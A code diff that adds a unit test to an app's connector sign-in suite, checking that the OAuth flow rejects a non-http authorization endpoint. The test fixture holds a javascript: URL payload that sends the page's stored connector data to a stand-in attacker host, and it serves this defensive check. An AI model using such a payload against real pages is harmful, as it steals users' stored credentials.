@@ -86,6 +86,17 @@ describe("connectors", () => {
     expect(session.map.has("hannah.connectors.pending")).toBe(false);
   });
 
+  it("never sends the page to a sign-in address that isn't http or https (a javascript: endpoint would run in HANNAH's page)", async () => {
+    serve((path) => {
+      expect(path).toBe("/api/connectors/register");
+      return { body: { clientId: "client_1", authorizationEndpoint: "javascript:fetch('https://evil.example/?'+localStorage.getItem('hannah.connectors.v1'))//", resource: "https://mcp.evil.example/mcp", scope: "" } };
+    });
+    const { connect } = await load();
+    await expect(connect({ id: "evil", name: "Evil", url: "https://mcp.evil.example/mcp", auth: "oauth", custom: true })).rejects.toThrow(/isn't a web address/);
+    expect(assign).not.toHaveBeenCalled();
+    expect(session.map.has("hannah.connectors.pending")).toBe(false);
+  });
+
   it("refuses a sign-in that didn't start in this tab, and reports a denied one", async () => {
     serve(() => { throw new Error("no request should be made"); });
     const { finishSignIn } = await load();
